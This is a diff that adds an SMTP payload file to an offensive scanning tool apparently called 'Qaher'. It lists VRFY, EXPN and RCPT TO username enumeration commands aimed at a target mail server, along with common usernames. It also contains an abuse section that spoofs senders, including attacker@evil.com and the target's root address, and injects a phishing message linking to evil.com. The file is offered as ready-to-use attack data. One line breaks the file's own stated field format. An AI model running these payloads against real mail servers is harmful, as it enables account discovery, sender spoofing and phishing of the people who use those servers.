@@ -1,0 +1,58 @@
+# ======================================================
+# SMTP Enumeration - Username Enumeration & SMTP Abuse Payloads
+# Description: VRFY, EXPN, RCPT TO enumeration, common usernames for SMTP discovery
+# Count: 40 payloads
+# Usage: qaher -target host:port -payload payloads/smtp_enum.txt -type smtp_enum
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|command|type|severity
+
+# ========== VRFY Enumeration (8) ==========
+VRFY root|vrfy|root_user|high
+VRFY admin|vrfy|admin_user|high
+VRFY postmaster|vrfy|postmaster|high
+VRFY test|vrfy|test_user|medium
+VRFY info|vrfy|info_user|medium
+VRFY sales|vrfy|sales_user|medium
+VRFY support|vrfy|support_user|medium
+VRFY backup|vrfy|backup_user|medium
+
+# ========== EXPN Enumeration (5) ==========
+EXPN root|expn|root|high
+EXPN admin|expn|admin|high
+EXPN postmaster|expn|postmaster|high
+EXPN abuse|expn|abuse|medium
+EXPN list|expn|mailing_list|high
+
+# ========== RCPT TO Enumeration (10) ==========
+RCPT TO:<root@target.com>|rcpt_to|root|high
+RCPT TO:<admin@target.com>|rcpt_to|admin|high
+RCPT TO:<postmaster@target.com>|rcpt_to|postmaster|high
+RCPT TO:<noreply@target.com>|rcpt_to|noreply|medium
+RCPT TO:<support@target.com>|rcpt_to|support|medium
+RCPT TO:<info@target.com>|rcpt_to|info|high
+RCPT TO:<sales@target.com>|rcpt_to|sales|medium
+RCPT TO:<test@target.com>|rcpt_to|test|medium
+RCPT TO:<hr@target.com>|rcpt_to|hr|medium
+RCPT TO:<contact@target.com>|rcpt_to|contact|medium
+
+# ========== Common Usernames (10) ==========
+admin|username|common|high
+root|username|common|high
+test|username|common|medium
+user|username|common|medium
+guest|username|common|low
+mail|username|service|high
+nobody|username|system|low
+daemon|username|system|low
+www|username|web|medium
+backup|username|system|medium
+
+# ========== SMTP Abuse / Header Injection (7) ==========
+MAIL FROM:<attacker@evil.com>|mail_from|spoof|high
+MAIL FROM:<root@target.com>|mail_from|spoof_admin|critical
+RCPT TO:<user@target.com>|rcpt_to|user|medium
+DATA\r\nFrom: attacker@evil.com\r\nTo: victim@target.com\r\nSubject: Phishing\r\n\r\nClick here: http://evil.com\r\n.\r\n|data_inject|phishing|critical
+MAIL FROM:<>|mail_from|bounce|null|medium
+RCPT TO:<user@target.com>|rcpt_to|verify_user|high
+HELO localhost|helo|localhost|low
